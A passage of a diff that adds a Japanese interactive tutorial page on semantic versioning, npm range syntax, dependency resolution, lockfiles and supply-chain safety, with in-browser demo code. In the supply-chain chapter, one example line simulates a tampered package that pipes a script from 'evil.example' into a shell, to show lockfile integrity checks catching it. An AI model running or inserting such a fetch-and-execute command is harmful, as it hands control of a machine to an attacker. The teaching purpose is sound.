@@ -1,0 +1,646 @@
+<!DOCTYPE html>
+<html lang="ja" data-theme="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>依存関係とバージョン管理入門 — セマンティック バージョニング・^ と ~・ロックファイル</title>
+  <meta name="description" content="ライブラリのバージョン番号の意味（semver）、^1.2.3 や ~1.2.3 の範囲指定、依存関係の解決とダイヤモンド依存、ロックファイルとサプライチェーン対策を、ブラウザで動く範囲判定器と依存解決器で学ぶ" />
+  <meta name="guide-category" content="computer" />
+  <link rel="stylesheet" href="../assets/guide.css" />
+</head>
+<body>
+  <canvas id="confettiCanvas"></canvas>
+
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-logo" id="brandLogo"></div>
+      <span class="brand-title" id="brandTitle">Interactive Guide</span>
+      <span class="brand-badge" id="brandBadge">Template</span>
+    </div>
+    <div class="topbar-right">
+      <div class="progress-pill">
+        <span id="progressText">0 / 0 完了</span>
+        <div class="progress-bar-wrap"><div class="progress-bar-fill" id="progressBar"></div></div>
+      </div>
+      <button class="icon-btn" id="themeToggle" aria-label="テーマ切替">☀️<span class="btn-label"> ライト</span></button>
+      <button class="icon-btn" id="resetBtn" aria-label="進捗リセット">↺<span class="btn-label"> リセット</span></button>
+    </div>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" aria-label="チャプター一覧">
+      <div class="sidebar-section-label">カリキュラム</div>
+      <div class="sidebar-nav" id="sidebarNav"></div>
+      <div class="sidebar-footer" id="sidebarFooter">各チャプターのライブデモを触ると完了マークが付きます。</div>
+    </aside>
+    <main class="main" id="mainRoot"></main>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <script>
+    // ---------------------------------------------------------------------
+    // npm 方式の semver 範囲判定（このページ用の簡易実装）
+    //   対応: 1.2.3 / ^ / ~ / x・* / >= > <= < = の組み合わせ（空白区切りで AND、|| で OR）
+    //   プレリリース（1.2.0-beta.1）は、同じ x.y.z にプレリリース付きの条件がある範囲でだけ一致する
+    // ---------------------------------------------------------------------
+    const Semver = (() => {
+      const parse = (v) => {
+        const m = String(v).trim().match(/^v?(\d+)\.(\d+)\.(\d+)(?:-([0-9A-Za-z.-]+))?$/);
+        if (!m) return null;
+        return { major: +m[1], minor: +m[2], patch: +m[3], pre: m[4] ? m[4].split(".") : [], raw: m[0].replace(/^v/, "") };
+      };
+      function compare(a, b) {
+        for (const k of ["major", "minor", "patch"]) if (a[k] !== b[k]) return a[k] < b[k] ? -1 : 1;
+        if (!a.pre.length || !b.pre.length) return a.pre.length ? -1 : b.pre.length ? 1 : 0;   // プレリリースは正式版より前
+        for (let i = 0; i < Math.max(a.pre.length, b.pre.length); i++) {
+          const x = a.pre[i], y = b.pre[i];
+          if (x === undefined) return -1;
+          if (y === undefined) return 1;
+          const nx = /^\d+$/.test(x), ny = /^\d+$/.test(y);
+          if (nx && ny && +x !== +y) return +x < +y ? -1 : 1;
+          if (nx !== ny) return nx ? -1 : 1;
+          if (x !== y) return x < y ? -1 : 1;
+        }
+        return 0;
+      }
+      // 部分的な版（1 / 1.2 / 1.x）を [下限, 上限) に展開
+      function partial(s) {
+        const m = s.match(/^v?(\d+|[xX*])(?:\.(\d+|[xX*]))?(?:\.(\d+|[xX*]))?(?:-([0-9A-Za-z.-]+))?$/);
+        if (!m) throw new Error("読めない版: " + s);
+        const wild = (x) => x === undefined || /^[xX*]$/.test(x);
+        const [M, mi, p] = [m[1], m[2], m[3]];
+        if (wild(M)) return { lo: null, hi: null };
+        if (wild(mi)) return { lo: [+M, 0, 0, []], hi: [+M + 1, 0, 0] };
+        if (wild(p)) return { lo: [+M, +mi, 0, []], hi: [+M, +mi + 1, 0] };
+        return { exact: [+M, +mi, +p, m[4] ? m[4].split(".") : []] };
+      }
+      const V = (a) => ({ major: a[0], minor: a[1], patch: a[2], pre: a[3] || [] });
+      const preLo = (a) => ({ major: a[0], minor: a[1], patch: a[2], pre: ["0"] });   // 上限を「x.y.z-0 未満」にしてプレリリースを除外
+      function comparators(range) {
+        const out = [];
+        const toks = range.trim().replace(/(>=|<=|>|<|=|\^|~)\s+/g, "$1").split(/\s+/).filter(Boolean);
+        for (let i = 0; i < toks.length; i++) {
+          if (toks[i + 1] === "-" && toks[i + 2]) {   // 1.2.3 - 2.3.4
+            const a = partial(toks[i]), b = partial(toks[i + 2]);
+            out.push([">=", V(a.exact || a.lo)]);
+            if (b.exact) out.push(["<=", V(b.exact)]); else if (b.hi) out.push(["<", preLo(b.hi)]);
+            i += 2; continue;
+          }
+          const m = toks[i].match(/^(>=|<=|>|<|=|\^|~)?(.*)$/), op = m[1] || "", p = partial(m[2]);
+          if (op === "^" || op === "~") {
+            const base = p.exact || p.lo;
+            if (!base) continue;
+            const [M, mi, pa] = base;
+            const hasMinor = /^v?\d+\.\d+/.test(m[2]), hasPatch = /^v?\d+\.\d+\.\d+/.test(m[2]);
+            let hi;
+            if (op === "~") hi = hasMinor ? [M, mi + 1, 0] : [M + 1, 0, 0];
+            else hi = M > 0 || !hasMinor ? [M + 1, 0, 0] : mi > 0 || !hasPatch ? [0, mi + 1, 0] : [0, 0, pa + 1];
+            out.push([">=", V(base)], ["<", preLo(hi)]);
+          } else if (op === "" || op === "=") {
+            if (p.exact) out.push(["=", V(p.exact)]);
+            else if (p.lo) out.push([">=", V(p.lo)], ["<", preLo(p.hi)]);
+          } else {
+            const b = p.exact || (op === ">" || op === "<=" ? p.hi : p.lo);
+            if (!b) continue;
+            if (p.exact) out.push([op, V(b)]);
+            else if (op === ">") out.push([">=", V(b)]);
+            else if (op === "<=") out.push(["<", preLo(b)]);
+            else out.push([op, V(b)]);
+          }
+        }
+        return out;
+      }
+      function satisfies(version, range) {
+        const v = parse(version);
+        if (!v) return false;
+        return range.split("||").some((part) => {
+          const cs = comparators(part);
+          const ok = cs.every(([op, c]) => {
+            const r = compare(v, c);
+            return op === ">=" ? r >= 0 : op === ">" ? r > 0 : op === "<=" ? r <= 0 : op === "<" ? r < 0 : r === 0;
+          });
+          if (!ok || !v.pre.length) return ok;
+          // プレリリースは、同じ x.y.z でプレリリース付きの条件があるときだけ許可
+          return cs.some(([, c]) => c.pre.length && c.pre[0] !== "0" && c.major === v.major && c.minor === v.minor && c.patch === v.patch);
+        });
+      }
+      const sort = (vs) => [...vs].sort((a, b) => compare(parse(a), parse(b)));
+      const maxSatisfying = (vs, range) => sort(vs.filter((v) => satisfies(v, range))).pop() ?? null;
+      return { parse, compare, satisfies, sort, maxSatisfying };
+    })();
+
+    // 1 行目: 範囲（複数なら 1 行に 1 つずつ、--- まで）、--- の下: 候補のバージョン
+    function rangeLab(src) {
+      const [head, body] = src.includes("---") ? src.split("---") : [src, "0.2.5 0.3.0 1.2.3 1.2.10 1.3.0 1.9.9 2.0.0 2.0.0-beta.1"];
+      const clean = (s) => s.split("\n").map((l) => l.replace(/#.*$/, "").trim()).filter(Boolean);
+      const versions = clean(body).join(" ").split(/\s+/).filter(Boolean);
+      const bad = versions.filter((v) => !Semver.parse(v));
+      if (bad.length) return "バージョンとして読めません: " + bad.join(", ");
+      const out = ["候補: " + Semver.sort(versions).join("  "), ""];
+      for (const r of clean(head)) {
+        try {
+          const hits = Semver.sort(versions.filter((v) => Semver.satisfies(v, r)));
+          out.push(r.padEnd(18) + " → " + (hits.length ? hits.join("  ") : "（一致なし）") + (hits.length ? "   ★ 入るのは " + hits[hits.length - 1] : ""));
+        } catch (e) { out.push(r.padEnd(18) + " → " + e.message); }
+      }
+      return out.join("\n");
+    }
+
+    // 依存解決器: 「名前@版: 依存 範囲, 依存 範囲」の行で公開済みパッケージを、「app: …」で自分の依存を書く。
+    // 各パッケージは 1 つの版だけを選ぶ（pip・Bundler・Cargo の同一メジャー内などと同じ制約）。新しい版から試し、行き詰まったら戻る
+    function resolveLab(src) {
+      const registry = {}, rootDeps = [];
+      for (const raw of src.split("\n")) {
+        const line = raw.replace(/#.*$/, "").trim();
+        if (!line) continue;
+        const [lhs, rhs = ""] = line.split(":");
+        const deps = rhs.split(",").map((d) => d.trim()).filter(Boolean).map((d) => { const i = d.indexOf(" "); return { name: d.slice(0, i), range: d.slice(i + 1).trim() }; });
+        if (lhs.trim() === "app") { rootDeps.push(...deps); continue; }
+        const [name, ver] = lhs.trim().split("@");
+        if (!Semver.parse(ver)) throw new Error("版が読めません: " + lhs);
+        (registry[name] ||= {})[ver] = deps;
+      }
+      const log = [];
+      let steps = 0;
+      function solve(queue, chosen, depth) {
+        if (++steps > 2000) throw new Error("試行回数の上限に達しました");
+        if (!queue.length) return chosen;
+        const [{ name, range, from }, ...rest] = queue;
+        const pad = "  ".repeat(depth);
+        if (chosen[name]) {
+          if (Semver.satisfies(chosen[name], range)) return solve(rest, chosen, depth);
+          log.push(pad + "✗ " + from + " は " + name + " " + range + " が必要だが、すでに " + name + "@" + chosen[name] + " を選んでいる → 戻る");
+          return null;
+        }
+        const cands = Semver.sort(Object.keys(registry[name] || {}).filter((v) => Semver.satisfies(v, range))).reverse();
+        if (!cands.length) { log.push(pad + "✗ " + name + " " + range + "（" + from + " が要求）を満たす版が公開されていない → 戻る"); return null; }
+        for (const v of cands) {
+          log.push(pad + "→ " + name + "@" + v + " を試す（" + from + " の " + range + "）");
+          const deps = registry[name][v].map((d) => ({ ...d, from: name + "@" + v }));
+          const r = solve([...rest, ...deps], { ...chosen, [name]: v }, depth + 1);
+          if (r) return r;
+        }
+        return null;
+      }
+      const result = solve(rootDeps.map((d) => ({ ...d, from: "app" })), {}, 0);
+      return log.join("\n") + "\n\n" + (result
+        ? "■ 解決できた（試行 " + steps + " 回）\n" + Object.entries(result).map(([n, v]) => "  " + n + "@" + v).join("\n")
+        : "■ 解決できない: すべての条件を同時に満たす組み合わせが無い（試行 " + steps + " 回）");
+    }
+
+    const GUIDE_CONFIG = {
+      meta: {
+        title: "依存関係とバージョン — semver とロックファイル",
+        badge: "Computer",
+        storageKey: "tg_hw_semver_v1",
+        defaultTheme: "dark",
+        accent: "#34d399",
+        accentWarm: "#38bdf8",
+        sidebarNote: "範囲判定器と依存解決器はこのページに入っている簡易実装で、npm の範囲指定の主なルールに合わせてあります。ターミナルは npm 11 で実際に実行したサンプル出力です。",
+        logoSvg: `<svg width="26" height="26" viewBox="0 0 32 32" fill="none">
+          <rect x="2" y="2" width="28" height="28" rx="8" fill="url(#sv1)"/>
+          <text x="16" y="20.5" text-anchor="middle" font-family="Menlo, monospace" font-weight="800" font-size="9" fill="#0b0d12">1.2.3</text>
+          <defs><linearGradient id="sv1" x1="2" y1="2" x2="30" y2="30"><stop stop-color="#34d399"/><stop offset="1" stop-color="#38bdf8"/></linearGradient></defs>
+        </svg>`
+      },
+
+      chapters: [
+        // ---------------------------------------------------------------
+        {
+          navTitle: "セマンティック バージョニング",
+          titleHtml: "セマンティック バージョニング — 番号に「互換性」の意味を持たせる",
+          leadHtml: "ライブラリのバージョン <code>1.4.2</code> の 3 つの数字は、<strong>MAJOR.MINOR.PATCH</strong> です。セマンティック バージョニング（semver 2.0.0）の約束では、後方互換性を壊す変更で MAJOR を、互換性を保った機能追加で MINOR を、互換性を保ったバグ修正で PATCH を上げます。この約束があるから、利用者は「1.x の範囲なら上げても大丈夫」と機械的に判断できます。ただし約束を守るのは人間なので、破られることもあります。",
+          blocks: [
+            {
+              type: "comparison-table",
+              heading: "どこを上げるか",
+              tag: { text: "規則", kind: "" },
+              highlightCol: 0,
+              headers: ["上げる数字", "変更の種類", "例", "利用者への影響"],
+              rows: [
+                ["<strong>MAJOR</strong>（1.4.2 → 2.0.0）", "後方互換性のない変更", "関数の削除・引数の意味の変更・対応環境の打ち切り", "コードの修正が必要になりうる"],
+                ["<strong>MINOR</strong>（1.4.2 → 1.5.0）", "互換性を保った機能追加", "新しい関数やオプションの追加", "そのまま上げられる"],
+                ["<strong>PATCH</strong>（1.4.2 → 1.4.3）", "互換性を保ったバグ修正", "計算ミスの修正", "そのまま上げられる"],
+                ["<strong>プレリリース</strong>（2.0.0-beta.1）", "正式版の前の試験版", "-alpha / -beta / -rc", "正式版 2.0.0 より前として並ぶ。普通の範囲指定では選ばれない"],
+                ["<strong>0.y.z</strong>", "初期開発中", "0.3.1", "何が変わってもおかしくない。npm の ^ は 0.y の y を MAJOR のように扱う"]
+              ]
+            },
+            {
+              type: "code-playground",
+              filename: "sort.js",
+              lang: "js",
+              autoRunInitial: true,
+              presets: [
+                {
+                  id: "sort",
+                  label: "版の並び順",
+                  code: `// 文字列として並べると 1.10.0 が 1.9.0 より前に来てしまう
+const versions = ["1.10.0", "1.2.0", "1.9.0", "1.2.0-alpha", "1.2.0-beta.2", "1.2.0-beta.11", "2.0.0-rc.1"];
+console.log("文字列順  :", [...versions].sort().join("  "));
+console.log("semver 順 :", Semver.sort(versions).join("  "));
+// プレリリースは正式版より前。beta.2 < beta.11 は数値として比べる`
+                },
+                {
+                  id: "bump",
+                  label: "どれを上げる？",
+                  code: `// 変更内容から次のバージョンを決める
+const bump = (v, kind) => {
+  const p = Semver.parse(v);
+  if (kind === "major") return (p.major + 1) + ".0.0";
+  if (kind === "minor") return p.major + "." + (p.minor + 1) + ".0";
+  return p.major + "." + p.minor + "." + (p.patch + 1);
+};
+const changes = [
+  ["引数の省略時の値を変えた（呼び出し側の結果が変わる）", "major"],
+  ["新しいオプション timeout を追加した", "minor"],
+  ["タイムゾーンの計算ミスを直した", "patch"]
+];
+let v = "1.4.2";
+for (const [desc, kind] of changes) { const next = bump(v, kind); console.log(v, "→", next.padEnd(6), kind.padEnd(5), desc); v = next; }`
+                }
+              ]
+            }
+          ]
+        },
+
+        // ---------------------------------------------------------------
+        {
+          navTitle: "範囲指定 ^ と ~",
+          titleHtml: "範囲指定 — ^1.2.3 と ~1.2.3 は何を許すか",
+          leadHtml: "<code>package.json</code> の <code>\"lodash\": \"^4.17.21\"</code> は、「4.17.21 以上で、互換性のある範囲なら新しい版でもよい」という意味です。<code>^</code>（キャレット）は MAJOR が同じ範囲、<code>~</code>（チルダ）は MINOR まで同じ範囲を許します。<code>npm install</code> は既定で <code>^</code> を付けて記録します。下の判定器の 1 行目以降に範囲、<code>---</code> の下に候補の版を書くと、どれが一致するかを表示します。",
+          blocks: [
+            {
+              type: "code-playground",
+              filename: "ranges.txt",
+              lang: "txt",
+              runLabel: "▶ 判定",
+              autoRunInitial: true,
+              run: (code) => rangeLab(code),
+              presets: [
+                { id: "caret", label: "^ と ~", code: "^1.2.3\n~1.2.3\n1.2.3\n1.x\n*\n---\n0.2.5 1.2.3 1.2.10 1.3.0 1.9.9 2.0.0 2.0.0-beta.1" },
+                { id: "zero", label: "0.x の ^", code: "^0.2.3\n^0.0.3\n~0.2.3\n---\n0.2.3 0.2.9 0.3.0 0.0.3 0.0.4 1.0.0" },
+                { id: "pre", label: "プレリリース", code: "^2.0.0\n^2.0.0-beta.1\n>=2.0.0-beta.1 <2.1.0\n---\n1.9.0 2.0.0-alpha.3 2.0.0-beta.1 2.0.0-beta.2 2.0.0 2.0.1 2.1.0-beta.1" },
+                { id: "compare", label: "比較演算子", code: ">=1.2.0 <2.0.0\n>1.2.3\n<=1.3\n1.2.3 - 1.4\n^1.0.0 || ^2.0.0\n---\n1.1.9 1.2.0 1.2.3 1.3.5 1.4.0 1.5.0 2.3.0 3.0.0" }
+              ]
+            },
+            {
+              type: "comparison-table",
+              heading: "言語ごとの範囲指定",
+              tag: { text: "比較", kind: "diff" },
+              highlightCol: 1,
+              headers: ["エコシステム", "「1.2 以上・2.0 未満」の書き方", "既定の解釈・注意"],
+              rows: [
+                ["npm / pnpm / Yarn（JS）", "<code>^1.2.0</code>", "<code>npm install</code> は <code>^</code> 付きで記録"],
+                ["Cargo（Rust）", "<code>\"1.2\"</code>（<code>^</code> を省略してよい）", "何も付けなければ <code>^</code> と同じ"],
+                ["Bundler（Ruby）", "<code>\"~&gt; 1.2\"</code>", "<code>~&gt; 1.2.3</code> は 1.2.3 以上 1.3 未満（最後の桁だけ動く）"],
+                ["pip（Python）", "<code>~=1.2</code> または <code>&gt;=1.2,&lt;2</code>", "<code>~=1.2.3</code> は 1.2.3 以上 1.3 未満"],
+                ["Go modules", "<code>require example.com/m v1.2.0</code>", "範囲ではなく最低版を書く。v2 以上は import パスに <code>/v2</code> を付けた別モジュール"]
+              ]
+            }
+          ]
+        },
+
+        // ---------------------------------------------------------------
+        {
+          navTitle: "依存関係の解決",
+          titleHtml: "依存関係の解決 — 条件を全部満たす組み合わせを探す",
+          leadHtml: "自分のアプリが使うライブラリも、別のライブラリに依存しています。パッケージマネージャは、すべての依存の範囲指定を<strong>同時に満たす</strong>版の組み合わせを探します。1 つのパッケージに 1 つの版しか入れられない環境（Python の 1 つの仮想環境、Ruby の Bundler など）では、2 つのライブラリが同じパッケージの違う範囲を要求する<strong>ダイヤモンド依存</strong>が、解決できない原因になります。下の依存解決器は、新しい版から試して行き詰まったら戻る（バックトラック）方式で探します。",
+          blocks: [
+            {
+              type: "code-playground",
+              filename: "registry.txt",
+              lang: "txt",
+              runLabel: "▶ 解決",
+              autoRunInitial: true,
+              run: (code) => resolveLab(code),
+              presets: [
+                { id: "ok", label: "素直に解ける", code: "# app: 自分のアプリの依存\napp: web ^2.0.0, log ^1.0.0\n# 公開されている版と、その依存\nweb@2.0.0: log ^1.0.0\nweb@2.1.0: log ^1.4.0\nlog@1.0.0\nlog@1.4.0\nlog@1.5.2\nlog@2.0.0" },
+                { id: "backtrack", label: "戻って解く", code: "app: web ^2.0.0, db ^3.0.0\nweb@2.0.0: log ^1.0.0\nweb@2.1.0: log ^2.0.0\ndb@3.0.0: log ^1.2.0\nlog@1.2.0\nlog@1.9.0\nlog@2.0.0\n# 最新の web@2.1.0 は log 2 系が必要だが、db は log 1 系が必要 → web を 2.0.0 に下げれば解ける" },
+                { id: "conflict", label: "解けない", code: "app: web ^2.0.0, db ^3.0.0\nweb@2.0.0: log ^2.0.0\nweb@2.1.0: log ^2.1.0\ndb@3.0.0: log ^1.0.0\ndb@3.1.0: log ^1.5.0\nlog@1.5.0\nlog@2.1.0\n# どの組み合わせでも log の 1 系と 2 系を同時に求められる" }
+              ]
+            },
+            {
+              type: "comparison-table",
+              heading: "ダイヤモンド依存への各エコシステムの答え",
+              tag: { text: "比較", kind: "diff" },
+              highlightCol: 1,
+              headers: ["エコシステム", "同じパッケージの複数の版", "結果"],
+              rows: [
+                ["npm（JS）", "入れられる（node_modules の入れ子に別々の版を置く）", "解決に失敗しにくい代わりに、同じライブラリが何重にも入って容量が増えることがある"],
+                ["Cargo（Rust）", "互換性のない版（1.x と 2.x）なら共存できる。同じ互換範囲では 1 つにまとめる", "型が別物になるので、版の違う型どうしは受け渡しできない"],
+                ["pip / Poetry / uv（Python）", "1 つの環境に 1 つの版だけ", "条件が両立しないと解決エラー（仮想環境を分けて避ける）"],
+                ["Go modules", "メジャーごとに別モジュール（/v2）。同じメジャーは 1 つ", "要求された中で最も高い「最低版」を選ぶ（Minimal Version Selection）ので、勝手に新しい版にはならない"]
+              ]
+            }
+          ]
+        },
+
+        // ---------------------------------------------------------------
+        {
+          navTitle: "ロックファイル",
+          titleHtml: "ロックファイル — 「今日入った版」を記録して再現する",
+          leadHtml: "範囲指定 <code>^4.17.0</code> のままだと、インストールした日によって入る版が変わります。昨日は動いたのに今日の CI では落ちる、という事故を防ぐのが<strong>ロックファイル</strong>です。実際に選ばれた版、ダウンロード元、中身のハッシュ値（integrity）まで記録し、次回からはそれをそのまま再現します。アプリケーションでは必ずコミットし、CI では「ロックファイルどおりにだけ入れる」コマンドを使います。ターミナルは<strong>サンプル出力</strong>（npm 11 で実行した実際の結果）です。",
+          blocks: [
+            {
+              type: "vsc-workbench",
+              workspaceName: "lock-lab",
+              runtimeLabel: "サンプル出力（実行はしません）",
+              initialExpanded: [],
+              welcomeCommand: "npm install is-number@^7.0.0",
+              welcomeButtonLabel: "▶ npm install is-number@^7.0.0 を実行",
+              initialFiles: {
+                "package.json": "{\n  \"name\": \"npmdemo\",\n  \"version\": \"1.0.0\",\n  \"license\": \"ISC\"\n}\n"
+              },
+              commands: [
+                {
+                  cmd: "npm install is-number@^7.0.0",
+                  step: "STEP 1",
+                  stepLabel: "追加",
+                  desc: "範囲指定で追加。package.json には範囲、package-lock.json には実際の版とハッシュが入る",
+                  openFile: "package-lock.json",
+                  output: ["", "added 1 package in 164ms"],
+                  mutate: (files) => {
+                    files.set("package.json", "{\n  \"name\": \"npmdemo\",\n  \"version\": \"1.0.0\",\n  \"license\": \"ISC\",\n  \"dependencies\": {\n    \"is-number\": \"^7.0.0\"\n  }\n}\n");
+                    files.set("package-lock.json", "{\n  \"name\": \"npmdemo\",\n  \"version\": \"1.0.0\",\n  \"lockfileVersion\": 3,\n  \"requires\": true,\n  \"packages\": {\n    \"\": {\n      \"name\": \"npmdemo\",\n      \"version\": \"1.0.0\",\n      \"license\": \"ISC\",\n      \"dependencies\": {\n        \"is-number\": \"^7.0.0\"\n      }\n    },\n    \"node_modules/is-number\": {\n      \"version\": \"7.0.0\",\n      \"resolved\": \"https://registry.npmjs.org/is-number/-/is-number-7.0.0.tgz\",\n      \"integrity\": \"sha512-41Cifkg6e8TylSpdtTpeLVMqvSBEVzTttHvERD741+pnZ8ANv0004MRL43QKPDlK9cGvNp6NZWZUBlbGXYxxng==\",\n      \"license\": \"MIT\",\n      \"engines\": {\n        \"node\": \">=0.12.0\"\n      }\n    }\n  }\n}\n");
+                  }
+                },
+                {
+                  cmd: "npm view is-number versions",
+                  step: "STEP 2",
+                  stepLabel: "公開済みの版",
+                  desc: "レジストリに公開されている版の一覧",
+                  output: ["[ '0.1.0', '0.1.1', '1.0.0', '1.1.0', '1.1.1', '1.1.2', '2.0.0', '2.0.1', '2.0.2', '2.1.0', '3.0.0', '4.0.0', '5.0.0', '6.0.0', '7.0.0' ]"]
+                },
+                {
+                  cmd: "npm install is-number@6",
+                  step: "STEP 3",
+                  stepLabel: "古い版に",
+                  desc: "6 系に変えると、package.json は ^6.0.0 に書き換わる",
+                  openFile: "package.json",
+                  output: ["", "changed 1 package in 166ms"],
+                  mutate: (files) => {
+                    files.set("package.json", files.get("package.json").replace("^7.0.0", "^6.0.0"));
+                    files.set("package-lock.json", files.get("package-lock.json").replace(/\^7\.0\.0/g, "^6.0.0").replace("\"version\": \"7.0.0\"", "\"version\": \"6.0.0\"").replace("is-number-7.0.0.tgz", "is-number-6.0.0.tgz").replace(/"integrity": "[^"]+"/, "\"integrity\": \"sha512-（6.0.0 の中身のハッシュ）\""));
+                  }
+                },
+                {
+                  cmd: "npm outdated",
+                  step: "STEP 4",
+                  stepLabel: "更新の確認",
+                  desc: "Wanted は範囲内の最新、Latest は公開されている最新。^6.0.0 では 7.0.0 は入らない（MAJOR が違うため）",
+                  output: [
+                    "Package    Current  Wanted  Latest  Location                Depended by",
+                    "<span style=\"color:#f87171;\">is-number</span>    6.0.0   6.0.0   <span style=\"color:#c084fc;\">7.0.0</span>  node_modules/is-number  npmdemo"
+                  ]
+                },
+                {
+                  cmd: "rm -rf node_modules && npm ci",
+                  step: "STEP 5",
+                  stepLabel: "CI での再現",
+                  desc: "npm ci はロックファイルどおりにだけ入れる（package.json と食い違うとエラーで止まる）",
+                  output: ["", "added 1 package in 107ms"]
+                }
+              ]
+            },
+            {
+              type: "comparison-table",
+              heading: "主なロックファイル",
+              tag: { text: "表", kind: "" },
+              highlightCol: 1,
+              headers: ["道具", "ロックファイル", "記録どおりに入れるコマンド"],
+              rows: [
+                ["npm", "<code>package-lock.json</code>", "<code>npm ci</code>"],
+                ["pnpm / Yarn", "<code>pnpm-lock.yaml</code> / <code>yarn.lock</code>", "<code>pnpm install --frozen-lockfile</code> / <code>yarn install --immutable</code>（Yarn 2 以降）"],
+                ["Cargo", "<code>Cargo.lock</code>", "<code>cargo build --locked</code>"],
+                ["uv / Poetry", "<code>uv.lock</code> / <code>poetry.lock</code>", "<code>uv sync --locked</code> / <code>poetry install</code>"],
+                ["Bundler", "<code>Gemfile.lock</code>", "<code>bundle install</code>（<code>bundle config set frozen true</code> で変更を禁止）"],
+                ["Go modules", "<code>go.sum</code>（各モジュールのハッシュ。版自体は go.mod に記録）", "<code>go mod download</code> / <code>go build</code> がハッシュを照合"]
+              ]
+            }
+          ]
+        },
+
+        // ---------------------------------------------------------------
+        {
+          navTitle: "更新の運び方",
+          titleHtml: "依存の更新 — 放置も一気上げも危ない",
+          leadHtml: "依存を長く放置すると、セキュリティ修正が入らないうえ、いざ上げるときに何年分もの破壊的変更をまとめて受けることになります。一方、何も確かめずに全部上げるのも危険です。定番は、①<strong>小さく頻繁に</strong>上げる（Dependabot や Renovate が自動でプルリクエストを作る）、②<strong>テストと CI で確かめてから</strong>取り込む、③MAJOR の更新は<strong>変更履歴（CHANGELOG）と移行ガイドを読んで</strong>個別に行う、の 3 つです。",
+          blocks: [
+            {
+              type: "flag-builder",
+              heading: "npm install のオプションビルダー",
+              tag: { text: "ライブ", kind: "live" },
+              selects: [
+                {
+                  id: "kind",
+                  label: "依存の種類",
+                  options: [
+                    { value: "prod", label: "本番で使う（dependencies）" },
+                    { value: "dev", label: "開発だけ（devDependencies）" }
+                  ]
+                },
+                {
+                  id: "spec",
+                  label: "指定",
+                  options: [
+                    { value: "", label: "最新（範囲は ^ で記録）" },
+                    { value: "@^4.17.0", label: "@^4.17.0" },
+                    { value: "@4.17.21", label: "@4.17.21（版を固定）" }
+                  ]
+                }
+              ],
+              flags: [
+                { id: "exact", flag: "--save-exact", desc: "範囲ではなく決まった版を package.json に書く", checked: false },
+                { id: "dry", flag: "--dry-run", desc: "実際には変更せず、何が起きるかだけ表示", checked: false }
+              ],
+              build: (st) => {
+                const tokens = ["npm", "install", "lodash" + st.spec];
+                if (st.kind === "dev") tokens.push("--save-dev");
+                if (st.exact) tokens.push("--save-exact");
+                if (st.dry) tokens.push("--dry-run");
+                const recorded = st.exact || st.spec === "@4.17.21" ? "\"4.17.21\" のような固定の版" : st.spec === "@^4.17.0" ? "\"^4.17.0\"" : "\"^（その時の最新）\"";
+                return {
+                  tokens,
+                  plain: tokens.join(" "),
+                  previewHtml: "<strong>package.json の " + (st.kind === "dev" ? "devDependencies" : "dependencies") + " に記録:</strong> <code>" + recorded + "</code>" + (st.dry ? "（--dry-run なので実際には書かれない）" : "")
+                };
+              }
+            },
+            {
+              type: "checklist",
+              heading: "アプリとライブラリで方針が違う",
+              cards: [
+                {
+                  title: "アプリケーション（最終的に動かすもの）",
+                  items: [
+                    "ロックファイルを<strong>必ずコミット</strong>し、CI と本番は <code>npm ci</code> などで同じ版を入れる",
+                    "Dependabot / Renovate で小さな更新を自動で受け取り、テストが通れば取り込む",
+                    "古いランタイム（Node.js や Python 自体）のサポート終了日も追いかける"
+                  ]
+                },
+                {
+                  title: "ライブラリ（他の人に使われるもの）",
+                  items: [
+                    "依存は<strong>広めの範囲</strong>で書く（利用者のアプリで他のライブラリと共存しやすくする）",
+                    "ロックファイルは利用者には効かない（利用者側のロックファイルが使われる）",
+                    "自分の公開 API を変えたら MAJOR を上げ、CHANGELOG に移行方法を書く"
+                  ]
+                }
+              ]
+            }
+          ]
+        },
+
+        // ---------------------------------------------------------------
+        {
+          navTitle: "サプライチェーンの安全",
+          titleHtml: "サプライチェーン — 依存は「他人のコードを本番で動かす」こと",
+          leadHtml: "依存パッケージは、インストール時のスクリプトも含めて自分のマシンや本番で実行されます。乗っ取られたパッケージや、有名なパッケージに似せた名前の偽物（タイポスクワッティング）による攻撃は実際に何度も起きています。2016 年には、11 行の小さなパッケージ <code>left-pad</code> が npm から取り下げられ、それに依存していた多くのビルドが一斉に失敗しました。ロックファイルのハッシュ照合は「前回と同じ中身か」は保証しますが、「中身が安全か」は保証しません。",
+          blocks: [
+            {
+              type: "code-playground",
+              filename: "integrity.js",
+              lang: "js",
+              autoRunInitial: true,
+              presets: [
+                {
+                  id: "sri",
+                  label: "integrity の照合",
+                  code: `// ロックファイルの integrity は「sha512-」+ 中身の SHA-512 を Base64 にしたもの
+const sri = async (text) => "sha512-" + btoa(String.fromCharCode(...new Uint8Array(await crypto.subtle.digest("SHA-512", new TextEncoder().encode(text)))));
+
+const published = "module.exports = (n) => typeof n === 'number';";
+const locked = await sri(published);
+console.log("ロックファイルの記録:", locked.slice(0, 40) + "…");
+
+const downloads = {
+  "同じ中身": published,
+  "1 文字すり替え": published.replace("number", "numbr"),
+  "悪意のあるコード追加": published + "\\nrequire('child_process').exec('curl evil.example | sh');"
+};
+for (const [label, body] of Object.entries(downloads)) {
+  console.log(label.padEnd(10), (await sri(body)) === locked ? "✓ 一致 → インストール" : "✗ 不一致 → インストールを中止");
+}`
+                },
+                {
+                  id: "typo",
+                  label: "似た名前を見つける",
+                  code: `// 有名パッケージとの編集距離が 1〜2 の名前は要注意（タイポスクワッティング）
+const popular = ["react", "lodash", "express", "axios", "chalk", "moment"];
+const dist = (a, b) => {
+  const d = Array.from({ length: a.length + 1 }, (_, i) => [i, ...Array(b.length).fill(0)]);
+  for (let j = 1; j <= b.length; j++) d[0][j] = j;
+  for (let i = 1; i <= a.length; i++) for (let j = 1; j <= b.length; j++)
+    d[i][j] = Math.min(d[i - 1][j] + 1, d[i][j - 1] + 1, d[i - 1][j - 1] + (a[i - 1] === b[j - 1] ? 0 : 1));
+  return d[a.length][b.length];
+};
+for (const name of ["reacct", "lodahs", "expres", "axois", "chalk", "left-pad"]) {
+  const near = popular.find((p) => p !== name && dist(p, name) <= 2);
+  console.log(name.padEnd(9), name === "chalk" ? "本物" : near ? "⚠ " + near + " に似ている" : "—");
+}`
+                }
+              ]
+            },
+            {
+              type: "checklist",
+              heading: "依存を安全に保つ",
+              cards: [
+                {
